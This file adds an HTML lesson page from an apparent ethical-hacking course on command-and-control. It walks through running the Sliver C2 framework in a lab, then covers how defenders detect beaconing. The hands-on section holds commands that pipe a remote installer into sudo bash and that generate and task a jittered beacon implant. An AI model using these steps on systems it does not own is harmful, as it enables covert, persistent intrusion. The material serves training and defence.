@@ -1,0 +1,127 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Command & Control (C2) · Ethical Edge</title>
+<meta name="description" content="How attackers keep control of a foothold through command-and-control channels — beacons, implants and redirectors — explained and run against your own lab, always paired with what the defender sees.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Chakra+Petch:wght@500;600;700&family=IBM+Plex+Mono:wght@400;500;600&family=IBM+Plex+Sans:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/report.css">
+</head>
+<body data-lesson="RT.5">
+<nav>
+  <div class="nav-in">
+    <a href="index.html" class="brand"><span class="mark">#</span>Ethical&nbsp;Edge</a>
+    <div class="nav-links">
+      <a href="index.html">← Course</a>
+      <a href="practice.html">The Range</a>
+      <a href="labs.html">Code Labs</a>
+      <button class="theme-btn" id="themeBtn" aria-label="Toggle theme">theme</button>
+    </div>
+  </div>
+</nav>
+
+<header class="hero">
+  <div class="wrap">
+    <div class="eyebrow">// Red Team RT.5 · Advanced · C2</div>
+    <h1>Command & control: keeping the foothold</h1>
+    <p class="standfirst">A reverse shell is a fragile thread. Real operators run a <em>command-and-control</em> channel: a quiet, resilient implant that beacons out and takes tasking. Understanding C2 is just as crucial for the blue team, because C2 traffic is one of the most catchable stages of an intrusion. We'll run an open-source C2 against the lab and watch exactly what it looks like from the defender's chair.</p>
+    <div class="meta"><span>⏱ ~35 min</span><span>📡 Hands-on: open-source C2 in the lab</span><span>🛡 Defense: detect the beacon</span></div>
+  </div>
+</header>
+
+<main>
+<div class="wrap">
+
+<div class="warn"><span>⚠️</span><div><b>Lab network only.</b> A C2 server and its implants only ever run on your own isolated lab subnet, talking to VMs you own. Pointing an implant at any machine you don't own is exactly the crime this course exists to prevent. We run everything on <code>192.168.64.0/24</code> / localhost and frame every step around detection.</div></div>
+
+<h2>What it is</h2>
+<p>Once you have execution on a host (RT.4), you need a way to keep issuing commands and getting output — reliably, through firewalls, and without a human babysitting a raw netcat session. That's <strong>command and control</strong> (ATT&amp;CK tactic TA0011). The compromised host runs an <strong>implant</strong> (also called a beacon or agent) that periodically <em>calls out</em> to a server the operator controls, asks "any tasks for me?", runs them, and returns results. Because the implant initiates the connection outbound, it sails through firewalls that block inbound — the same reason reverse shells work, done properly.</p>
+
+<h2>The anatomy of a C2</h2>
+<table class="t">
+  <tr><th>Piece</th><th>What it does</th></tr>
+  <tr><td><strong>Team server</strong></td><td>The operator's hub: holds sessions, tasks implants, stores loot. Multiple operators connect to it.</td></tr>
+  <tr><td><strong>Implant / beacon</strong></td><td>The code on the victim. "Interactive" = live shell; "beacon" = checks in on an interval to stay quiet.</td></tr>
+  <tr><td><strong>Listener</strong></td><td>The protocol the implant talks: HTTP(S), DNS, SMB named pipes. HTTPS is common because it blends with web traffic.</td></tr>
+  <tr><td><strong>Redirector</strong></td><td>A disposable relay in front of the team server so the real server's address never appears in the victim's logs.</td></tr>
+  <tr><td><strong>Beacon interval + jitter</strong></td><td>How often the implant calls home, with randomness so it isn't a perfect metronome. Slower + jittered = harder to spot.</td></tr>
+</table>
+<div class="callout"><span>📡</span><div><b>The tradeoff that defines C2:</b> faster check-ins = more responsive for the operator but noisier and easier to detect; slower, jittered beacons over HTTPS are stealthier but sluggish. Every real operator tunes this knob, and every good defender knows to look for the pattern it leaves.</div></div>
+
+<h2>Hands-on · Stand up a C2 in the lab</h2>
+<p><a href="https://github.com/BishopFox/sliver" target="_blank" rel="noopener">Sliver</a> is a widely used open-source C2, popular precisely because red <em>and</em> blue teams study it. Run the server on your Kali VM and the implant on a second lab VM.</p>
+<pre><span class="c"># on the lab attacker VM — install &amp; start the server</span>
+curl https://sliver.sh/install | sudo bash
+sliver-server
+
+<span class="c"># inside the sliver console: start an HTTPS listener</span>
+sliver &gt; https
+<span class="c"># generate an implant that beacons back, slowly and jittered (quiet)</span>
+sliver &gt; generate beacon --http 192.168.64.10 --seconds 60 --jitter 30 --save /tmp/impl
+<span class="c"># 192.168.64.10 = YOUR lab server. 60s interval, ±30s jitter.</span></pre>
+<p>Copy that implant to your <em>own</em> target VM (simulating the RT.4 payload landing) and run it. Back in the console you'll see it check in:</p>
+<pre>sliver &gt; beacons                      <span class="c"># lists your implant, last check-in time</span>
+sliver &gt; use &lt;beacon-id&gt;
+sliver (BEACON) &gt; whoami               <span class="c"># task queued, runs on next check-in</span>
+sliver (BEACON) &gt; ls
+sliver (BEACON) &gt; interactive          <span class="c"># upgrade to a live session when you need speed</span></pre>
+<p>You now have durable control of a lab box through a channel that survives reboots of your shell and looks, on the wire, like periodic HTTPS requests. That's the operator reality the rest of the engagement runs on.</p>
+
+<h2>Now flip the chair · what the defender sees</h2>
+<p>This is why understanding C2 is a blue-team superpower. Run a capture on the target VM while the beacon runs and look at the pattern:</p>
+<pre><span class="c"># on the target VM, watch its own outbound connections</span>
+sudo tcpdump -n -i any host 192.168.64.10
+<span class="c"># you'll see a request roughly every ~60s (±jitter) to the same host — a beacon fingerprint</span>
+
+<span class="c"># list established outbound connections and the process behind them</span>
+sudo lsof -i -nP | grep ESTABLISHED
+ss -tnp</pre>
+<p>The tells that give C2 away, even over HTTPS:</p>
+<ul>
+  <li><strong>Beaconing regularity.</strong> Normal browsing is bursty and varied; a beacon is a steady heartbeat to one host. Tools like <a href="https://www.activecountermeasures.com/free-tools/rita/" target="_blank" rel="noopener">RITA</a> and Zeek score connections for exactly this rhythm.</li>
+  <li><strong>Odd process making network calls.</strong> Why is a document viewer or a random binary in <code>/tmp</code> talking to the internet on a schedule?</li>
+  <li><strong>New or rare destination.</strong> First-seen domains, fresh certificates, or a server with no other users.</li>
+  <li><strong>JA3/TLS fingerprint + user-agent mismatches</strong> that don't match a real browser.</li>
+</ul>
+
+<h2>Defense · deny and detect the channel</h2>
+<ul>
+  <li><strong>Egress filtering.</strong> Workstations rarely need to talk anywhere except through a proxy. Default-deny outbound breaks most C2 at the first beacon (see <a href="payloads-reverse-shells.html">P.1</a>).</li>
+  <li><strong>Beacon analytics.</strong> Feed network logs (Zeek/firewall) into RITA or a SIEM rule that flags regular check-ins to a single external host.</li>
+  <li><strong>EDR behavioral rules.</strong> Alert when an unusual process opens a network socket, or when office apps spawn shells.</li>
+  <li><strong>DNS monitoring.</strong> DNS-based C2 hides in name lookups — watch for high-volume or high-entropy queries to one domain.</li>
+  <li><strong>TLS inspection where lawful/appropriate,</strong> plus blocking newly-registered domains.</li>
+</ul>
+
+<h2>Real-world scenario</h2>
+<p>Your implant from RT.4 is beaconing every 5 minutes over HTTPS through a redirector, so the client's proxy logs just show periodic requests to a plausible-looking CDN domain. For nine days nobody notices — that's a finding. On day ten a threat hunter runs RITA over the week's connection logs, and one internal host jumps out: it's been making an almost perfectly regular request to the same external host, 288 times a day, while its user was on holiday. One pivot into the EDR shows the calls come from a binary that shouldn't exist. The hunt team pulls the host, and your access dies. The report's punchline: the C2 was invisible to signature tools but obvious to behavioral analytics — the client had the logs all along and just wasn't looking at them that way. The fix is a scheduled RITA job, not a new product.</p>
+
+<h2>Quick check</h2>
+<details class="q"><summary>1. Why does an implant call <em>out</em> instead of the operator connecting in?</summary><p>Firewalls block unsolicited inbound connections but usually allow outbound. An implant that initiates the connection reaches the operator's server through the firewall, and HTTPS lets it blend with normal web traffic.</p></details>
+<details class="q"><summary>2. What is "beaconing" and why does it betray C2 even over HTTPS?</summary><p>The implant checks in on an interval. Even encrypted, the <em>pattern</em> — regular, repeated connections to one host — stands out from bursty human browsing, so behavioral analytics can flag it without decrypting anything.</p></details>
+<details class="q"><summary>3. Name two defenses that work on the channel regardless of the payload.</summary><p>Egress filtering (default-deny outbound, forcing traffic through a proxy) and beacon analytics on network logs (RITA/Zeek/SIEM) that flag regular check-ins to a single destination.</p></details>
+<details class="q"><summary>Challenge</summary><p>Run your lab beacon at a 10s interval, then at 300s with jitter, capturing both with tcpdump. Describe how the two look different to a defender, and which you'd pick as an operator trying to stay quiet.</p></details>
+
+<h2>Sources</h2>
+<ul class="src">
+  <li><a href="https://github.com/BishopFox/sliver" target="_blank" rel="noopener">Sliver C2 (open source)</a> · <a href="https://attack.mitre.org/tactics/TA0011/" target="_blank" rel="noopener">ATT&amp;CK: Command and Control (TA0011)</a></li>
+  <li><a href="https://www.activecountermeasures.com/free-tools/rita/" target="_blank" rel="noopener">RITA — beacon detection on network logs</a> · <a href="https://zeek.org/" target="_blank" rel="noopener">Zeek network monitor</a></li>
+  <li><a href="https://github.com/salesforce/ja3" target="_blank" rel="noopener">JA3: TLS client fingerprinting for detection</a></li>
+</ul>
+
+<div class="backlinks">
+  <a href="redteam-initial-access.html">← Initial access</a>
+  <a href="redteam-evasion.html">Next: Evasion & OPSEC (defender-aware) →</a>
+</div>
+
+</div>
+</main>
+<footer><div>Red Team RT.5 · part of the <a href="index.html">Ethical Edge</a> course.</div></footer>
+<script src="assets/theme.js"></script>
+<script src="assets/progress.js"></script>
+<script src="assets/course.js"></script>
+</body>
+</html>
